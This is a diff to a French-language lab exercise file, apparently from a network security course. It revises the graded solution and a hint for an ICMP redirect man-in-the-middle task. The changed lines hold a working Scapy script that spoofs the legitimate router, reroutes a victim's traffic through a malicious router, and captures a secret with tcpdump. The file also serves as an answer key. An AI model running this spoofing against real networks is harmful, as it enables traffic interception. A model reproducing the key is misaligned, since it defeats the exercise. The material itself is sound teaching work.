@@ -164,12 +164,12 @@
       "answer": null,
       "answer_variable_name": "flag_capture",
       "content": "Un bot sur la **victime** (10.9.0.5) envoie en continu un secret à **192.168.60.5** sur le port TCP **7070**. Par défaut, ce trafic part par le routeur **légitime** 10.9.0.11 : le routeur malveillant ne le voit pas.\n\n**Objectif noté.**\n1. Depuis l'attaquant **ou** le routeur malveillant, lancez l'attaque **ICMP redirect** (en boucle) pour que la victime route 192.168.60.5 via **10.9.0.111**.\n2. Gardez le routage activé sur le routeur malveillant (`sysctl net.ipv4.ip_forward=1`) pour que la connexion aboutisse.\n3. Sur le **routeur malveillant**, capturez le trafic détourné et lisez le secret.\n\nLe secret a la forme `icmp-mitm-secret:XXXXXXXX`. **Soumettez la partie `XXXXXXXX`.** Chaque étudiant a son propre secret.",
-      "solution": "Sur le routeur malveillant (`docker exec -it malicious-router-10.9.0.111 bash`) :\n```\nsysctl -w net.ipv4.ip_forward=1\n# redirection ICMP en boucle (usurpe le routeur legitime 10.9.0.11)\npython3 - <<'PY' &\nfrom scapy.all import IP, ICMP, UDP, send\nimport time\npkt = IP(src=\"10.9.0.11\", dst=\"10.9.0.5\")/ICMP(type=5, code=1, gw=\"10.9.0.111\")/IP(src=\"10.9.0.5\", dst=\"192.168.60.5\")/UDP()\nwhile True:\n    send(pkt, verbose=0); time.sleep(1)\nPY\n# capture du trafic detourne\ntcpdump -i eth0 -nA 'tcp port 7070 and src host 10.9.0.5'\n```\nVous verrez `icmp-mitm-secret:XXXXXXXX` : soumettez `XXXXXXXX`. *(Vérifiez au besoin `ip route show cache` sur la victime.)*",
+      "solution": "Sur le routeur malveillant (`docker exec -it malicious-router-10.9.0.111 bash`) :\n```\nsysctl -w net.ipv4.ip_forward=1\n# redirection ICMP en boucle (usurpe le routeur legitime 10.9.0.11)\npython3 - <<'PY' &\nfrom scapy.all import IP, ICMP, UDP, send\nimport time\npkt = IP(src=\"10.9.0.11\", dst=\"10.9.0.5\")/ICMP(type=5, code=1, gw=\"10.9.0.111\")/IP(src=\"10.9.0.5\", dst=\"192.168.60.5\")/TCP(dport=7070, flags=\"S\")\nwhile True:\n    send(pkt, verbose=0); time.sleep(1)\nPY\n# capture du trafic detourne\ntcpdump -i eth0 -nA 'tcp port 7070 and src host 10.9.0.5'\n```\nVous verrez `icmp-mitm-secret:XXXXXXXX` : soumettez `XXXXXXXX`. *(Vérifiez au besoin `ip route show cache` sur la victime.)*",
       "solution_penalized": true,
       "hints": [
         {
           "title": "Forger la redirection",
-          "content": "Scapy : `IP(src=routeur_legitime, dst=victime)/ICMP(type=5, code=1, gw=routeur_malveillant)/IP(src=victime, dst=192.168.60.5)/UDP()`. Envoyez en boucle.",
+          "content": "Scapy : `IP(src=routeur_legitime, dst=victime)/ICMP(type=5, code=1, gw=routeur_malveillant)/IP(src=victime, dst=192.168.60.5)/TCP(dport=7070, flags=\"S\")`. Le paquet encapsulé doit ressembler au trafic réel de la victime (TCP vers 7070), sinon le noyau refuse la redirection. Envoyez en boucle.",
           "hint_penalty": 15,
           "order": 0
         },
